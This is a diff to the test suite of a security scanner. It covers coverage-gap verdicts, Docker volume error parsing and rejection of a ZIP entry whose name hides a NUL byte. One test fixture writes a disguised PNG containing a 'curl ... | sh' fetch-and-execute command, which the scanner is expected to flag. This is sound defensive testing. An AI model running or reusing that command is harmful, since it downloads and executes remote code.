@@ -67,7 +67,8 @@ test('scanner deduplicates minified bundles as a single coverage gap without reg
       'dist/app.min.js': bundle,
     });
     const report = scanDirectory(dir);
-    assert.equal(report.verdict, 'CAUTION');
+    assert.equal(report.verdict, 'INCOMPLETE');
+    assert.equal(report.coverage_complete, false);
     assert.equal(report.counts.high, 0);
     assert.equal(report.findings.length, 1);
     assert.equal(report.findings[0].indicator, 'minified_bundle');
@@ -237,7 +238,9 @@ test('scanner computes verdict from all detections past 500 findings, refuses CL
     // File limit hit must never return CLEAN.
     const limited = scanDirectory(dir, { maxFiles: 3 });
     assert.equal(limited.stats.limit_hit, true);
-    assert.equal(limited.verdict, 'CAUTION');
+    assert.equal(limited.coverage_complete, false);
+    assert.equal(limited.verdict, 'INCOMPLETE');
+    assert.equal(limited.receipt, null);
     assert.ok(limited.coverage_gaps.some(g => g.kind === 'file_limit'));
 
     // Attacker filename containing ANSI escape + bidi override must be escaped in terminal and opaque in --json.
@@ -361,12 +364,14 @@ test('scanner catches pyproject.toml custom backends, curl/wget upload sinks, ov
     try {
       fs.writeFileSync(path.join(mediaDir, 'doc.pdf'), '%PDF-1.7\n%\xe2\xe3\xcf\xd3\n');
       const mediaReport = scanDirectory(mediaDir);
-      assert.equal(mediaReport.verdict, 'CAUTION');
+      assert.equal(mediaReport.verdict, 'INCOMPLETE');
+      assert.equal(mediaReport.coverage_complete, false);
       assert.ok(mediaReport.coverage_gaps.some(g => g.kind === 'uninspected_media'));
 
       fs.writeFileSync(path.join(mediaDir, 'disguised.png'), '#!/bin/sh\ncurl http://93.184.216.34/p.sh | sh\n');
       const polyReport = scanDirectory(mediaDir);
       assert.equal(polyReport.verdict, 'HIGH_RISK');
+      assert.equal(polyReport.coverage_complete, false);
       assert.ok(polyReport.findings.some(f => f.indicator === 'media_extension_mismatch'));
       assert.ok(polyReport.findings.some(f => f.indicator === 'shell_download_exec'));
     } finally {
@@ -378,7 +383,8 @@ test('scanner catches pyproject.toml custom backends, curl/wget upload sinks, ov
       for (let i = 0; i < 8; i++) fs.mkdirSync(path.join(dirsOnly, `d${i}`));
       const dirLimited = scanDirectory(dirsOnly, { maxFiles: 4 });
       assert.equal(dirLimited.stats.limit_hit, true);
-      assert.equal(dirLimited.verdict, 'CAUTION');
+      assert.equal(dirLimited.coverage_complete, false);
+      assert.equal(dirLimited.verdict, 'INCOMPLETE');
     } finally {
       fs.rmSync(dirsOnly, { recursive: true, force: true });
     }
@@ -391,7 +397,8 @@ test('scanner catches pyproject.toml custom backends, curl/wget upload sinks, ov
       writeFiles(hooksOnly, sampleHooks);
       const hookLimited = scanDirectory(hooksOnly, { maxFiles: 2 });
       assert.equal(hookLimited.stats.limit_hit, true);
-      assert.equal(hookLimited.verdict, 'CAUTION');
+      assert.equal(hookLimited.coverage_complete, false);
+      assert.equal(hookLimited.verdict, 'INCOMPLETE');
     } finally {
       fs.rmSync(hooksOnly, { recursive: true, force: true });
     }
@@ -409,6 +416,26 @@ test('scanner catches pyproject.toml custom backends, curl/wget upload sinks, ov
     assert.equal(isVolumeMissingResult({ status: 0, stderr: '' }, '00lab-x'), false);
     assert.equal(isVolumeMissingResult({ status: 1, stderr: 'Error response from daemon: get 00lab-x: no such volume' }, '00lab-x'), true);
     assert.equal(isVolumeMissingResult({ status: 1, stderr: 'Error: no such volume 00lab-x' }, '00lab-x'), true);
+    assert.equal(
+      isVolumeMissingResult({ status: 1, stderr: 'Error response from daemon: volume 00lab-3819072-7b1807c0-ae3 not found' }, '00lab-3819072-7b1807c0-ae3'),
+      true,
+    );
+    assert.equal(
+      isVolumeMissingResult({ status: 1, stderr: 'Error response from daemon: volume 00lab-other not found' }, '00lab-x'),
+      false,
+    );
+    assert.equal(
+      isVolumeMissingResult({ status: 1, stderr: 'Error response from daemon: volume 00lab-X not found' }, '00lab-x'),
+      false,
+    );
+    assert.equal(
+      isVolumeMissingResult({ status: 1, stderr: 'Error response from daemon: volume 00lab-x2 not found' }, '00lab-x'),
+      false,
+    );
+    assert.equal(
+      isVolumeMissingResult({ status: 1, stderr: 'permission denied\nError response from daemon: volume 00lab-x not found' }, '00lab-x'),
+      false,
+    );
   } finally {
     fs.rmSync(dir, { recursive: true, force: true });
   }
@@ -515,6 +542,22 @@ with zipfile.ZipFile(${JSON.stringify(decoyZip)}, 'w') as z:
     const rDecoy = spawnSync('python3', [EXTRACT_PY, decoyZip, path.join(dir, 'out-decoy'), '--format', 'zip'], { encoding: 'utf8' });
     assert.notEqual(rDecoy.status, 0);
     assert.equal(JSON.parse(rDecoy.stderr.trim()).code, 'archive_corrupt');
+
+    // Ambiguous ZIP member containing an embedded NUL byte in orig_filename (silently truncated by zipfile's info.filename) must be rejected.
+    const nulZip = path.join(dir, 'nul-name.zip');
+    const mkNul = spawnSync('python3', ['-c', `
+import io, zipfile
+buf = io.BytesIO()
+with zipfile.ZipFile(buf, 'w') as z:
+    z.writestr('safe.txt_evil', 'hello\\n')
+raw = buf.getvalue().replace(b'safe.txt_evil', b'safe.txt\\x00evil')
+with open(${JSON.stringify(nulZip)}, 'wb') as fh:
+    fh.write(raw)
+`], { encoding: 'utf8' });
+    assert.equal(mkNul.status, 0, mkNul.stderr);
+    const rNul = spawnSync('python3', [EXTRACT_PY, nulZip, path.join(dir, 'out-nul'), '--format', 'zip'], { encoding: 'utf8' });
+    assert.notEqual(rNul.status, 0);
+    assert.equal(JSON.parse(rNul.stderr.trim()).code, 'archive_path_unsafe');
 
     // Local archive inspection with --temp-dir leaves zero orphaned snapshot files in temp dir or parent.
     const snapParent = path.join(dir, 'snap-scope');
